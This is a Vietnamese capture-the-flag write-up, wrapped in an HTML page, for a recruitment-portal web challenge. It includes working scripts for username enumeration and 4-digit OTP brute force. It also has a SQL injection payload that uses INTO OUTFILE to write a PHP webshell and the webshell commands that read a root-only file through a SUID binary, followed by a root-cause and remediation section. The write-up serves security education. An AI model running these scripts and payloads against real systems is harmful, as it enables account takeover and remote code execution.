@@ -1,0 +1,408 @@
+<!doctype html>
+<html lang="vi">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width,initial-scale=1">
+  <meta name="theme-color" content="#090b0b">
+  <title>FU Career | Hoang Ngoc Lam</title>
+  <meta name="description" content="Từ username enumeration và OTP yếu đến SQL injection trong chức năng preview, RCE và local privilege escalation.">
+  <link rel="stylesheet" href="../../../static/css/writeup.css">
+</head>
+<body>
+  <div class="noise" aria-hidden="true"></div>
+  <header class="article-header">
+    <a class="brand" href="../../../">HL<span>//</span>SEC</a>
+    <a class="back-link" href="../../../#writeups">← Tất cả writeup</a>
+  </header>
+  <main>
+    <section class="article-hero">
+      <div class="article-kicker"><span>LYKN CTF 2026</span><span>Web</span></div>
+      <h1>FU Career</h1>
+      <p class="article-summary">Từ username enumeration và OTP yếu đến SQL injection trong chức năng preview, RCE và local privilege escalation.</p>
+      <div class="article-meta">
+        <span>2026-07-19</span>
+        <span>19 phút</span>
+        <span>Hard</span>
+        <span>Hoàn tất</span>
+      </div>
+      <div class="skill-tags"><span>OTP brute force</span><span>SQLi</span><span>RCE</span><span>Privilege escalation</span></div>
+    </section>
+    
+    <div class="article-layout">
+      <article class="writeup-body"><blockquote>
+<p>Challenge: FU Career<br>Category: Web<br>Goal: Escalate privileges to admin and achieve Remote Code Execution<br>Solved flag: <code>LYKN{default_credential_sqli2rce_r0n4d0_m3ss1}</code></p>
+</blockquote>
+<h2 id="1-challenge-info">1. Challenge Info</h2>
+<p>FU Career là một web challenge mô phỏng cổng tuyển dụng. Candidate có thể đăng ký tài khoản, đăng nhập, nộp CV và theo dõi trạng thái hồ sơ. HR admin có dashboard nội bộ để quản lý CV và preview file ứng viên.</p>
+<p>Mục tiêu của đề:</p>
+<pre><code class="language-text">Escalate your privileges to admin and achieve Remote Code Execution (RCE).
+</code></pre>
+<p><img src="../../../static/img/lyknctf/fu-career/assets/lyknctf-writeup/01-challenge-info.svg" alt="Challenge info"></p>
+<p>Sơ đồ tổng quan chain:</p>
+<p><img src="../../../static/img/lyknctf/fu-career/assets/lyknctf-writeup/attack-chain.svg" alt="Attack chain"></p>
+<h2 id="2-recon-ban-dau">2. Recon Ban Đầu</h2>
+<p>Target instance có dạng:</p>
+<pre><code class="language-text">http://&lt;instance-id&gt;.51.79.140.18.nip.io:8080
+</code></pre>
+<p>Các endpoint quan trọng sau khi quan sát UI/source:</p>
+<pre><code class="language-text">/login.php
+/register.php
+/forgot.php
+/reset.php
+/dashboard.php
+/admin.php
+/preview.php
+/upload.php
+/uploads/
+</code></pre>
+<p><img src="../../../static/img/lyknctf/fu-career/assets/lyknctf-writeup/02-home-page.svg" alt="Home page"></p>
+<p>Trang có chức năng forgot password. Đây là điểm đáng chú ý vì đề ghi <code>rockyou.txt will not be useful</code>, tức không nên brute force password thông thường.</p>
+<h2 id="3-source-code-review">3. Source Code Review</h2>
+<p>Các file quan trọng trong source:</p>
+<pre><code class="language-text">forplayer/src/config.php
+forplayer/src/forgot.php
+forplayer/src/reset.php
+forplayer/src/admin.php
+forplayer/src/preview.php
+forplayer/init.sql
+forplayer/mysql.cnf
+forplayer/Dockerfile
+</code></pre>
+<h3 id="31-reset-otp-yeu">3.1. Reset OTP Yếu</h3>
+<p>Trong <code>forgot.php</code>, OTP được tạo bằng 4 chữ số:</p>
+<pre><code class="language-php">$otp = sprintf(&quot;%04d&quot;, mt_rand(0, 9999));
+</code></pre>
+<p>Trong <code>reset.php</code>, không có rate limit, không có lockout theo IP/user/session. Vì vậy có thể brute force từ <code>0000</code> tới <code>9999</code>.</p>
+<h3 id="32-admin-preview-sql-injection">3.2. Admin Preview SQL Injection</h3>
+<p>Trong <code>preview.php</code>:</p>
+<pre><code class="language-php">$cv_id = $_POST[&#39;cv_id&#39;] ?? &#39;&#39;;
+$query = &quot;SELECT * FROM cv_submissions WHERE id = $cv_id&quot;;
+$result = @mysqli_query($conn, $query);
+</code></pre>
+<p><code>cv_id</code> được nối trực tiếp vào SQL query, không ép kiểu và không dùng prepared statement.</p>
+<h3 id="33-dieu-kien-dan-toi-rce">3.3. Điều Kiện Dẫn Tới RCE</h3>
+<p>Trong <code>init.sql</code>, MySQL app user có quyền <code>FILE</code>:</p>
+<pre><code class="language-sql">GRANT FILE ON *.* TO &#39;ctf&#39;@&#39;localhost&#39;;
+</code></pre>
+<p>Trong <code>mysql.cnf</code>, <code>secure_file_priv</code> bị tắt:</p>
+<pre><code class="language-ini">secure_file_priv = &quot;&quot;
+</code></pre>
+<p>Trong <code>Dockerfile</code>, thư mục uploads writable:</p>
+<pre><code class="language-dockerfile">RUN mkdir -p /var/www/html/uploads \
+    &amp;&amp; echo &quot;Seed CV for recruitment review.&quot; &gt; /var/www/html/uploads/seed_cv.txt \
+    &amp;&amp; chmod 777 /var/www/html/uploads
+</code></pre>
+<p>Vì vậy SQL injection có thể ghi file PHP vào webroot bằng <code>INTO OUTFILE</code>.</p>
+<h3 id="34-local-privilege-escalation">3.4. Local Privilege Escalation</h3>
+<p>Trong <code>Dockerfile</code>:</p>
+<pre><code class="language-dockerfile">RUN chmod u+s /usr/bin/csvtool
+
+COPY part2.txt /part2.txt
+RUN chmod 0400 /part2.txt &amp;&amp; chown root:root /part2.txt
+</code></pre>
+<p>Webshell chạy dưới user <code>www-data</code>, không đọc trực tiếp được <code>/part2.txt</code>. Nhưng <code>csvtool</code> có SUID nên có thể dùng để đọc part2.</p>
+<h2 id="4-tim-username-admin">4. Tìm Username Admin</h2>
+<p>Ban đầu thử <code>admin</code> nhưng live instance báo không tồn tại. Sau đó enum các username từ hint/source/UI.</p>
+<p>Script enum:</p>
+<pre><code class="language-python">import requests
+
+BASE = &quot;http://&lt;instance-id&gt;.51.79.140.18.nip.io:8080&quot;
+
+headers = {
+    &quot;User-Agent&quot;: &quot;Mozilla/5.0&quot;
+}
+
+candidates = [
+    &quot;admin&quot;,
+    &quot;administrator&quot;,
+    &quot;hr&quot;,
+    &quot;hradmin&quot;,
+    &quot;hr.admin&quot;,
+    &quot;admin.hr&quot;,
+    &quot;recruiter&quot;,
+    &quot;recruitment&quot;,
+    &quot;talent&quot;,
+    &quot;talent.acquisition&quot;,
+    &quot;lan&quot;,
+    &quot;ntlan&quot;,
+    &quot;lannt&quot;,
+    &quot;lan.nt&quot;,
+    &quot;nt.lan&quot;,
+    &quot;lan.nt.hr&quot;,
+    &quot;hr.lan.nt&quot;,
+    &quot;nguyenthilan&quot;,
+    &quot;nguyen.thi.lan&quot;,
+    &quot;thi.lan&quot;,
+    &quot;lan.nguyen&quot;,
+    &quot;nguyen.lan&quot;,
+    &quot;fpt.hr&quot;,
+    &quot;fptcareer&quot;,
+    &quot;career&quot;,
+    &quot;career.hr&quot;,
+    &quot;fedu.hr&quot;,
+    &quot;fedu-career&quot;,
+    &quot;fpteducation&quot;,
+    &quot;candidate.demo&quot;,
+]
+
+for username in candidates:
+    s = requests.Session()
+    s.headers.update(headers)
+
+    r = s.post(
+        BASE + &quot;/forgot.php&quot;,
+        data={&quot;username&quot;: username},
+        allow_redirects=False,
+    )
+
+    location = r.headers.get(&quot;Location&quot;, &quot;&quot;)
+    if r.status_code == 302 and &quot;reset.php&quot; in location:
+        print(&quot;[+] valid username:&quot;, username, &quot;-&gt;&quot;, location)
+    else:
+        print(&quot;[-]&quot;, username)
+</code></pre>
+<p>Lần enum đầu chỉ thấy:</p>
+<pre><code class="language-text">[+] valid username: candidate.demo -&gt; reset.php?username=candidate.demo
+</code></pre>
+<p><img src="../../../static/img/lyknctf/fu-career/assets/lyknctf-writeup/03-username-enum-candidate-only.svg" alt="Candidate username enum"></p>
+<p>Sau khi kiểm tra footer của trang, thấy email HR:</p>
+<pre><code class="language-text">hr.fehn@fe.edu.vn
+</code></pre>
+<p>Thử phần local-part của email:</p>
+<pre><code class="language-text">hr.fehn
+</code></pre>
+<p>Kết quả:</p>
+<pre><code class="language-text">[+] valid hr.fehn reset.php?username=hr.fehn
+</code></pre>
+<p><img src="../../../static/img/lyknctf/fu-career/assets/lyknctf-writeup/04-enum-hr-fehn.svg" alt="HR username enum"></p>
+<h2 id="5-brute-force-otp">5. Brute Force OTP</h2>
+<p>Reset password cho <code>hr.fehn</code>:</p>
+<pre><code class="language-python">import requests
+
+BASE = &quot;http://&lt;instance-id&gt;.51.79.140.18.nip.io:8080&quot;
+USER = &quot;hr.fehn&quot;
+PASS = &quot;P@ssw0rd123&quot;
+
+headers = {
+    &quot;User-Agent&quot;: &quot;Mozilla/5.0&quot;
+}
+
+s = requests.Session()
+s.headers.update(headers)
+
+s.post(BASE + &quot;/forgot.php&quot;, data={&quot;username&quot;: USER})
+
+for i in range(10000):
+    otp = f&quot;{i:04d}&quot;
+    r = s.post(
+        BASE + f&quot;/reset.php?username={USER}&quot;,
+        data={
+            &quot;otp&quot;: otp,
+            &quot;password&quot;: PASS,
+        },
+        allow_redirects=False,
+    )
+
+    if r.status_code == 302 and &quot;login.php&quot; in r.headers.get(&quot;Location&quot;, &quot;&quot;):
+        print(&quot;[+] OTP:&quot;, otp)
+        break
+</code></pre>
+<p>Ví dụ output lúc solve:</p>
+<pre><code class="language-text">[+] OTP: 4209
+</code></pre>
+<p><img src="../../../static/img/lyknctf/fu-career/assets/lyknctf-writeup/05-otp-bruteforce.svg" alt="OTP brute force"></p>
+<p>Sau đó login:</p>
+<pre><code class="language-text">username: hr.fehn
+password: P@ssw0rd123
+</code></pre>
+<h2 id="6-sai-huong-candidatedemo-khong-phai-admin">6. Sai Hướng: candidate.demo Không Phải Admin</h2>
+<p>Trong quá trình solve, reset được <code>candidate.demo</code>, nhưng dashboard chỉ hiện role <code>Applicant</code>.</p>
+<p><img src="../../../static/img/lyknctf/fu-career/assets/lyknctf-writeup/06-user-dashboard-applicant.svg" alt="Applicant dashboard"></p>
+<p>Khi gọi <code>preview.php</code> bằng session của <code>candidate.demo</code>, app redirect về dashboard:</p>
+<pre><code class="language-bash">curl -i \
+  -H &quot;User-Agent: Mozilla/5.0&quot; \
+  -b &quot;PHPSESSID=&lt;CANDIDATE_SESSION&gt;&quot; \
+  -X POST \
+  -d &quot;cv_id=1&quot; \
+  &quot;http://&lt;instance-id&gt;.51.79.140.18.nip.io:8080/preview.php&quot;
+</code></pre>
+<p>Kết quả:</p>
+<pre><code class="language-text">HTTP/1.1 302 Found
+Location: dashboard.php
+</code></pre>
+<p>Lưu ý quan trọng: nếu dùng <code>curl</code> mặc định không có <code>User-Agent</code> giống browser, server có thể trả:</p>
+<pre><code class="language-text">HTTP/1.1 403 Forbidden
+</code></pre>
+<p>Điều này từng gây nhiễu lúc solve. Cần thêm:</p>
+<pre><code class="language-bash">-H &quot;User-Agent: Mozilla/5.0&quot;
+</code></pre>
+<h2 id="7-admin-dashboard-va-part-1">7. Admin Dashboard Và Part 1</h2>
+<p>Sau khi login <code>hr.fehn</code>, vào:</p>
+<pre><code class="language-text">/dashboard.php
+</code></pre>
+<p>App chuyển tới <code>/admin.php</code>.</p>
+<p>Trong admin dashboard có part1:</p>
+<pre><code class="language-text">LYKN{default_cred
+</code></pre>
+<p><img src="../../../static/img/lyknctf/fu-career/assets/lyknctf-writeup/07-admin-dashboard-part1.svg" alt="Admin dashboard part1"></p>
+<p>Có thể xác nhận qua webshell sau này bằng:</p>
+<pre><code class="language-bash">grep -n part /var/www/html/admin.php
+</code></pre>
+<p>Kết quả lúc solve:</p>
+<pre><code class="language-text">17:      &lt;h2&gt;part1: LYKN{default_cred&lt;/h2&gt;
+</code></pre>
+<h2 id="8-khai-thac-sqli-o-previewphp">8. Khai Thác SQLi Ở preview.php</h2>
+<p>Test request hợp lệ:</p>
+<pre><code class="language-bash">curl -i \
+  -H &quot;User-Agent: Mozilla/5.0&quot; \
+  -b &quot;PHPSESSID=&lt;ADMIN_SESSION&gt;&quot; \
+  -X POST \
+  -d &quot;cv_id=1&quot; \
+  &quot;http://&lt;instance-id&gt;.51.79.140.18.nip.io:8080/preview.php&quot;
+</code></pre>
+<p>Vì query trả về 9 cột trong bảng <code>cv_submissions</code>, payload <code>UNION SELECT</code> cần đủ 9 giá trị.</p>
+<p>Webshell PHP:</p>
+<pre><code class="language-php">&lt;?php system($_GET[&#39;c&#39;]);?&gt;
+</code></pre>
+<p>Hex:</p>
+<pre><code class="language-text">0x3c3f7068702073797374656d28245f4745545b2763275d293b3f3e
+</code></pre>
+<p>Payload ghi webshell:</p>
+<pre><code class="language-bash">curl -i \
+  -H &quot;User-Agent: Mozilla/5.0&quot; \
+  -b &quot;PHPSESSID=&lt;ADMIN_SESSION&gt;&quot; \
+  -X POST \
+  --data-urlencode &quot;cv_id=0 UNION SELECT 1,1,0x3c3f7068702073797374656d28245f4745545b2763275d293b3f3e,4,5,6,7,8,9 INTO OUTFILE &#39;/var/www/html/uploads/shell2.php&#39;-- -&quot; \
+  &quot;http://&lt;instance-id&gt;.51.79.140.18.nip.io:8080/preview.php&quot;
+</code></pre>
+<p><img src="../../../static/img/lyknctf/fu-career/assets/lyknctf-writeup/08-preview-sqli-request.svg" alt="Preview SQLi request"></p>
+<p>Ghi chú:</p>
+<ul>
+<li>Dùng <code>--data-urlencode</code> để tránh lỗi encode payload.</li>
+<li><code>INTO OUTFILE</code> không ghi đè file cũ. Nếu file đã tồn tại, đổi tên sang <code>shell3.php</code>, <code>a.php</code>, ...</li>
+<li>Sau khi ghi file, response có thể không đẹp hoặc redirect, nhưng file vẫn có thể đã được tạo.</li>
+</ul>
+<h2 id="9-xac-nhan-rce">9. Xác Nhận RCE</h2>
+<p>Truy cập:</p>
+<pre><code class="language-text">http://&lt;instance-id&gt;.51.79.140.18.nip.io:8080/uploads/shell2.php?c=id
+</code></pre>
+<p>Output lúc solve:</p>
+<pre><code class="language-text">1 1 uid=33(www-data) gid=33(www-data) groups=33(www-data) 4 5 6 7 8 9
+</code></pre>
+<p><img src="../../../static/img/lyknctf/fu-career/assets/lyknctf-writeup/09-rce-id.svg" alt="RCE id"></p>
+<p>Các số <code>1 1 4 5 6 7 8 9</code> là rác sinh ra do nội dung webshell được ghi từ <code>UNION SELECT</code>. Phần quan trọng là:</p>
+<pre><code class="language-text">uid=33(www-data)
+</code></pre>
+<h2 id="10-doc-part-2">10. Đọc Part 2</h2>
+<p>Đọc <code>/part2.txt</code> bằng SUID <code>csvtool</code>:</p>
+<pre><code class="language-text">http://&lt;instance-id&gt;.51.79.140.18.nip.io:8080/uploads/shell2.php?c=/usr/bin/csvtool%20cat%20/part2.txt
+</code></pre>
+<p>Output lúc solve:</p>
+<pre><code class="language-text">1 1 ential_sqli2rce_r0n4d0_m3ss1} 4 5 6 7 8 9
+</code></pre>
+<p><img src="../../../static/img/lyknctf/fu-career/assets/lyknctf-writeup/10-read-part2.svg" alt="Read part2"></p>
+<p>Part2 thật là:</p>
+<pre><code class="language-text">ential_sqli2rce_r0n4d0_m3ss1}
+</code></pre>
+<p>Đừng lấy các giá trị rác <code>1 1</code> hoặc <code>4 5 6 7 8 9</code> vào flag.</p>
+<h2 id="11-ghep-flag">11. Ghép Flag</h2>
+<p>Part1:</p>
+<pre><code class="language-text">LYKN{default_cred
+</code></pre>
+<p>Part2:</p>
+<pre><code class="language-text">ential_sqli2rce_r0n4d0_m3ss1}
+</code></pre>
+<p>Ghép trực tiếp:</p>
+<pre><code class="language-text">LYKN{default_credential_sqli2rce_r0n4d0_m3ss1}
+</code></pre>
+<p><img src="../../../static/img/lyknctf/fu-career/assets/lyknctf-writeup/11-correct-submit.svg" alt="Correct submit"></p>
+<h2 id="12-timeline-qua-trinh-solve">12. Timeline Quá Trình Solve</h2>
+<pre><code class="language-text">1. Đọc mô tả: cần leo quyền admin và RCE.
+2. Recon route login/register/forgot/dashboard/upload.
+3. Thử username admin nhưng không tồn tại.
+4. Enum ra candidate.demo nhưng role chỉ là Applicant.
+5. Gặp 403 khi dùng curl, phát hiện cần User-Agent browser.
+6. Recon footer/email HR, suy luận username hr.fehn.
+7. Forgot password cho hr.fehn, brute force OTP 0000-9999.
+8. Reset password hr.fehn thành công, login HR admin.
+9. Vào admin.php lấy part1: LYKN{default_cred
+10. Khai thác SQLi ở preview.php qua cv_id.
+11. Dùng INTO OUTFILE ghi shell2.php vào /var/www/html/uploads.
+12. Gọi shell2.php?c=id xác nhận RCE dưới www-data.
+13. Dùng /usr/bin/csvtool cat /part2.txt đọc part2.
+14. Ghép flag và submit thành công.
+</code></pre>
+<h2 id="13-root-cause">13. Root Cause</h2>
+<p>Các lỗi bảo mật dẫn tới chain hoàn chỉnh:</p>
+<pre><code class="language-text">Weak password reset
+  -&gt; OTP 4 digits
+  -&gt; no rate limit
+  -&gt; username enumeration
+
+Broken access path
+  -&gt; admin account takeover
+
+SQL injection
+  -&gt; raw cv_id in SELECT query
+
+Dangerous MySQL privilege
+  -&gt; FILE privilege
+  -&gt; secure_file_priv disabled
+
+Unsafe webroot write
+  -&gt; writable /var/www/html/uploads
+  -&gt; PHP execution in uploads
+
+SUID misconfiguration
+  -&gt; csvtool SUID
+  -&gt; read root-only /part2.txt
+</code></pre>
+<h2 id="14-cach-va">14. Cách Vá</h2>
+<p>Password reset:</p>
+<pre><code class="language-text">- Không dùng OTP 4 chữ số.
+- Dùng token random dài, một lần dùng.
+- Thêm rate limit theo username/IP/session.
+- Không tiết lộ username tồn tại hay không.
+- Log và alert khi có nhiều lần nhập OTP sai.
+</code></pre>
+<p>SQL injection:</p>
+<pre><code class="language-php">$cv_id = (int) ($_POST[&#39;cv_id&#39;] ?? 0);
+$stmt = $conn-&gt;prepare(&quot;SELECT * FROM cv_submissions WHERE id = ?&quot;);
+$stmt-&gt;bind_param(&quot;i&quot;, $cv_id);
+$stmt-&gt;execute();
+$result = $stmt-&gt;get_result();
+</code></pre>
+<p>MySQL hardening:</p>
+<pre><code class="language-text">- Không cấp FILE privilege cho app user.
+- Bật secure_file_priv.
+- Không cho MySQL ghi vào webroot.
+</code></pre>
+<p>Upload hardening:</p>
+<pre><code class="language-text">- Lưu file upload ngoài webroot.
+- Không cho thực thi PHP trong thư mục uploads.
+- Kiểm tra MIME/content thay vì chỉ extension.
+</code></pre>
+<p>Linux hardening:</p>
+<pre><code class="language-text">- Không set SUID cho csvtool.
+- Audit SUID binary định kỳ:
+  find / -perm -4000 -type f 2&gt;/dev/null
+</code></pre>
+</article>
+      <nav class="article-toc" aria-label="Mục lục">
+    <p class="toc-eyebrow">Mục lục bài viết</p>
+    <ol>
+      <li class="toc-level-2"><a href="#1-challenge-info">1. Challenge Info</a></li><li class="toc-level-2"><a href="#2-recon-ban-dau">2. Recon Ban Đầu</a></li><li class="toc-level-2"><a href="#3-source-code-review">3. Source Code Review</a></li><li class="toc-level-3"><a href="#31-reset-otp-yeu">3.1. Reset OTP Yếu</a></li><li class="toc-level-3"><a href="#32-admin-preview-sql-injection">3.2. Admin Preview SQL Injection</a></li><li class="toc-level-3"><a href="#33-dieu-kien-dan-toi-rce">3.3. Điều Kiện Dẫn Tới RCE</a></li><li class="toc-level-3"><a href="#34-local-privilege-escalation">3.4. Local Privilege Escalation</a></li><li class="toc-level-2"><a href="#4-tim-username-admin">4. Tìm Username Admin</a></li><li class="toc-level-2"><a href="#5-brute-force-otp">5. Brute Force OTP</a></li><li class="toc-level-2"><a href="#6-sai-huong-candidatedemo-khong-phai-admin">6. Sai Hướng: candidate.demo Không Phải Admin</a></li><li class="toc-level-2"><a href="#7-admin-dashboard-va-part-1">7. Admin Dashboard Và Part 1</a></li><li class="toc-level-2"><a href="#8-khai-thac-sqli-o-previewphp">8. Khai Thác SQLi Ở preview.php</a></li><li class="toc-level-2"><a href="#9-xac-nhan-rce">9. Xác Nhận RCE</a></li><li class="toc-level-2"><a href="#10-doc-part-2">10. Đọc Part 2</a></li><li class="toc-level-2"><a href="#11-ghep-flag">11. Ghép Flag</a></li><li class="toc-level-2"><a href="#12-timeline-qua-trinh-solve">12. Timeline Quá Trình Solve</a></li><li class="toc-level-2"><a href="#13-root-cause">13. Root Cause</a></li><li class="toc-level-2"><a href="#14-cach-va">14. Cách Vá</a></li>
+    </ol>
+  </nav>
+    </div>
+    <aside class="scope-note">
+      <strong>Phạm vi đạo đức.</strong>
+      Nội dung mô tả kỹ thuật trong môi trường CTF/lab được cấp quyền. Không áp dụng lên hệ thống thực khi chưa có sự cho phép rõ ràng.
+    </aside>
+  </main>
+  <footer>
+    <p>Hoang Ngoc Lam · Web Application Security · Offensive Security</p>
+    <a href="mailto:lamnhoang7805@gmail.com">lamnhoang7805@gmail.com</a>
+  </footer>
+</body>
+</html>
